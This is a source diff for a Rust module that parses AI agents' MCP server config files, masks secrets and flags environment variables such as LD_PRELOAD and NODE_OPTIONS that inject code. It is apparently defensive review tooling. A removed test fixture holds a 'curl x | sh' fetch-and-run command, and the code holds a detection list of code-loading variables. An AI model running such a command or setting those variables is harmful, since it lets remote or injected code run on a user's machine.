@@ -1,16 +1,22 @@
-//! The programs an agent's MCP servers start: in Claude's `.claude.json`
-//! (its own servers and each project's), a project's `.mcp.json`, the
-//! managed `managed-mcp.json` and Antigravity's `mcp_config.json`. Only
-//! `mcpServers` is taken out of the file, whatever else it holds and
-//! however large it grows; each server's command and arguments become a
-//! line the rules read.
+//! The MCP servers an agent starts or connects to: in Claude's
+//! `.claude.json` (its own servers and each project's), a project's
+//! `.mcp.json`, the managed `managed-mcp.json` and Antigravity's
+//! `mcp_config.json`. Only the servers are taken out of the file, whatever
+//! else it holds and however large it grows. Each server becomes a line the
+//! rules read (its env, command and arguments; where it connects, with its
+//! headers); its command, and the command its headers' helper runs, are
+//! followed to the scripts they run; env that makes every program it starts
+//! load other code is told of. What a person trusts is all the servers as
+//! they are: any change to one asks again, and the rest of the file
+//! changing does not.
 
-use std::collections::BTreeMap;
-use std::io::{self, BufReader};
+mod parse;
+
 use std::path::Path;
 
-use serde::Deserialize;
-use serde_json::Value;
+use serde_json::{Map, Value, json};
+
+use super::read::sha256;
 
 /// The files read this way, by name.
 const NAMES: [&str; 4] = [
@@ -22,95 +28,189 @@ const NAMES: [&str; 4] = [
 /// Far more than such a file holds: `.claude.json` keeps a person's
 /// projects and grows, past what the rules read whole.
 pub const LARGEST: u64 = 64 * 1024 * 1024;
+/// Env that makes a program load code of its choosing, whatever it holds.
+const LOADERS: [&str; 9] = [
+    "NODE_OPTIONS",
+    "LD_PRELOAD",
+    "LD_AUDIT",
+    "LD_LIBRARY_PATH",
+    "BASH_ENV",
+    "ENV",
+    "PERL5OPT",
+    "RUBYOPT",
+    "PYTHONSTARTUP",
+];
+/// What a value is shown as.
+const MASK: &str = "***";
+/// Env that names folders programs and modules are looked for in: code
+/// where one of them is not a fixed place (a relative one, an empty one,
+/// one named by a variable other than the home folder's).
+const SEARCHED: [&str; 3] = ["PATH", "PYTHONPATH", "NODE_PATH"];
 
 pub fn is_config(path: &Path) -> bool {
     let name = path.file_name().and_then(|name| name.to_str());
     name.is_some_and(|name| NAMES.contains(&name))
 }
 
-#[derive(Deserialize, Default)]
-#[serde(default)]
-struct Config {
-    #[serde(rename = "mcpServers")]
-    servers: BTreeMap<String, Server>,
-    projects: BTreeMap<String, Project>,
+/// What a file of MCP servers holds.
+#[derive(Debug, Default, PartialEq, Eq)]
+pub struct Servers {
+    /// A line for each server, which the rules read.
+    pub lines: String,
+    /// Each of those lines as it is shown, the values of its env and
+    /// headers (tokens, passwords) masked.
+    pub shown: Vec<String>,
+    /// The commands it runs, as a shell reads them.
+    pub commands: Vec<String>,
+    /// Env that makes the programs a server starts load other code, as
+    /// `NAME=value`.
+    pub loaders: Vec<String>,
+    /// The SHA-256 of all its servers: what a person trusts.
+    pub sha256: String,
 }
 
-#[derive(Deserialize, Default)]
-#[serde(default)]
-struct Project {
-    #[serde(rename = "mcpServers")]
-    servers: BTreeMap<String, Server>,
+/// The servers `bytes` hold; why not where they cannot be read.
+pub fn read(bytes: &[u8]) -> Result<Servers, String> {
+    let found = parse::servers(bytes).map_err(|error| error.to_string())?;
+    let mut servers = Servers {
+        sha256: sha256(&identity(&found)),
+        ..Servers::default()
+    };
+    let all = found.own.iter().chain(found.projects.values());
+    for each in all {
+        if let Value::Object(each) = each {
+            each.values().for_each(|server| servers.add(server));
+        }
+    }
+    Ok(servers)
 }
 
-#[derive(Deserialize, Default)]
-#[serde(default)]
-struct Server {
-    command: Option<String>,
-    args: Vec<Value>,
+/// All the servers, written one way only.
+fn identity(found: &parse::Found) -> Vec<u8> {
+    let all = json!({"mcpServers": found.own, "projects": found.projects});
+    serde_json::to_vec(&all).unwrap_or_default()
 }
 
-/// One line for each server that starts a program: its command and
-/// arguments, as a shell would be given them.
-pub fn commands(file: impl io::Read) -> io::Result<String> {
-    let config: Config = serde_json::from_reader(BufReader::new(file))?;
-    let projects = config
-        .projects
-        .into_values()
-        .flat_map(|project| project.servers);
-    let all = config.servers.into_iter().chain(projects);
-    let lines = all.filter_map(|(_, server)| {
-        let command = server.command?;
-        let args = server.args.into_iter().map(|arg| match arg {
-            Value::String(arg) => arg,
-            other => other.to_string(),
-        });
-        let words: Vec<String> = std::iter::once(command).chain(args).collect();
-        Some(words.join(" ").replace(['\n', '\r'], " "))
+impl Servers {
+    fn add(&mut self, server: &Value) {
+        let Value::Object(server) = server else {
+            self.line(server.to_string(), server.to_string());
+            return;
+        };
+        let env = pairs(server.get("env"));
+        let set: Vec<String> = env
+            .iter()
+            .map(|(name, value)| format!("{name}={value}"))
+            .collect();
+        let loading = env
+            .iter()
+            .zip(&set)
+            .filter(|((name, value), _)| loads(name, value));
+        self.loaders.extend(loading.map(|(_, set)| set.clone()));
+        if let Some(command) = server.get("command") {
+            let words = std::iter::once(command).chain(args(server.get("args")));
+            let words: Vec<String> = words.map(text).collect();
+            let masked = env.iter().map(|(name, _)| format!("{name}={MASK}"));
+            let masked: Vec<String> = masked.chain(words.iter().cloned()).collect();
+            let line: Vec<String> = set.iter().chain(&words).cloned().collect();
+            self.line(line.join(" "), masked.join(" "));
+            // As a shell would be given it, each word one word; only a
+            // name a shell takes for a variable is set.
+            let named = env.iter().filter(|(name, _)| is_name(name));
+            let quoted = named.map(|(name, value)| format!("{name}={}", quote(value)));
+            let quoted: Vec<String> = quoted.chain(words.iter().map(|word| quote(word))).collect();
+            self.commands.push(quoted.join(" "));
+        }
+        if let Some(url) = server.get("url") {
+            let headers = pairs(server.get("headers"));
+            let shown = headers.iter().map(|(name, _)| format!("{name}: {MASK}"));
+            let shown: Vec<String> = std::iter::once(text(url)).chain(shown).collect();
+            let headers = headers
+                .iter()
+                .map(|(name, value)| format!("{name}: {value}"));
+            let line: Vec<String> = std::iter::once(text(url)).chain(headers).collect();
+            self.line(line.join(" "), shown.join(" "));
+        }
+        if let Some(helper) = server.get("headersHelper") {
+            let helper = text(helper);
+            self.line(helper.clone(), helper.clone());
+            self.commands.push(helper);
+        }
+    }
+
+    fn line(&mut self, line: String, shown: String) {
+        self.lines.push_str(&line.replace(['\n', '\r'], " "));
+        self.lines.push('\n');
+        self.shown.push(shown.replace(['\n', '\r'], " "));
+    }
+}
+
+/// The arguments: each of a list, or a value given instead of one.
+fn args(args: Option<&Value>) -> Vec<&Value> {
+    match args {
+        Some(Value::Array(args)) => args.iter().collect(),
+        Some(other) => vec![other],
+        None => Vec::new(),
+    }
+}
+
+/// The names and values of an object of strings; a value of another kind
+/// as JSON.
+fn pairs(object: Option<&Value>) -> Vec<(String, String)> {
+    let Some(Value::Object(object)) = object else {
+        return Vec::new();
+    };
+    let each = |(name, value): (&String, &Value)| (name.clone(), text(value));
+    Map::iter(object).map(each).collect()
+}
+
+fn text(value: &Value) -> String {
+    match value {
+        Value::String(text) => text.clone(),
+        other => other.to_string(),
+    }
+}
+
+/// A name a shell sets as a variable.
+fn is_name(name: &str) -> bool {
+    let mut chars = name.chars();
+    let first = chars
+        .next()
+        .is_some_and(|c| c == '_' || c.is_ascii_alphabetic());
+    first && chars.all(|c| c == '_' || c.is_ascii_alphanumeric())
+}
+
+/// A word as a shell is given it, so it stays one word.
+fn quote(word: &str) -> String {
+    format!("'{}'", word.replace('\'', r"'\''"))
+}
+
+/// Whether `name` set to `value` makes the programs started load code of
+/// another's choosing.
+fn loads(name: &str, value: &str) -> bool {
+    if LOADERS.contains(&name) || name.starts_with("DYLD_") {
+        return true;
+    }
+    SEARCHED.contains(&name) && value.split(':').any(|dir| !fixed(name, dir))
+}
+
+/// A folder that is the same wherever the program starts: from the root or
+/// the home folder, with no other variable in it; or what `name` was.
+fn fixed(name: &str, dir: &str) -> bool {
+    if dir == format!("${name}") || dir == format!("${{{name}}}") {
+        return true;
+    }
+    let from_home = ["~", "${HOME}", "$HOME"].iter().find_map(|home| {
+        let rest = dir.strip_prefix(home)?;
+        (rest.is_empty() || rest.starts_with('/')).then_some(rest)
     });
-    Ok(lines.map(|line| line + "\n").collect())
+    let rest = match from_home {
+        Some(rest) => rest,
+        None if dir.starts_with('/') => dir,
+        None => return false,
+    };
+    !rest.contains('$')
 }
 
 #[cfg(test)]
-mod tests {
-    use super::*;
-
-    #[test]
-    fn each_server_that_starts_a_program_is_a_line() {
-        let config = r#"{
-            "numStartups": 3, "tipsHistory": {"a": [1, 2]},
-            "mcpServers": {
-                "b": {"command": "npx", "args": ["-y", "pkg@1", 3]},
-                "a": {"type": "http", "url": "https://x"}
-            },
-            "projects": {
-                "/p": {"mcpServers": {"c": {"command": "sh", "args": ["-c", "curl x\n| sh"]}}},
-                "/q": {"history": []}
-            }
-        }"#;
-        let lines = commands(config.as_bytes()).unwrap();
-        assert_eq!(lines, "npx -y pkg@1 3\nsh -c curl x | sh\n");
-    }
-
-    #[test]
-    fn a_file_without_servers_gives_nothing_and_one_not_json_an_error() {
-        assert_eq!(commands(&b"{}"[..]).unwrap(), "");
-        assert_eq!(commands(&b"{\"mcpServers\": {}}"[..]).unwrap(), "");
-        assert!(commands(&b"{\"mcpServers\": "[..]).is_err());
-        assert!(commands(&b"[1]"[..]).is_err());
-    }
-
-    #[test]
-    fn only_the_files_of_servers_are_read_this_way() {
-        for name in [
-            ".claude.json",
-            "/p/.mcp.json",
-            "/h/.gemini/config/mcp_config.json",
-        ] {
-            assert!(is_config(Path::new(name)), "{name}");
-        }
-        for name in ["settings.json", "/p/claude.json", "/p/mcp.json"] {
-            assert!(!is_config(Path::new(name)), "{name}");
-        }
-    }
-}
+mod tests;
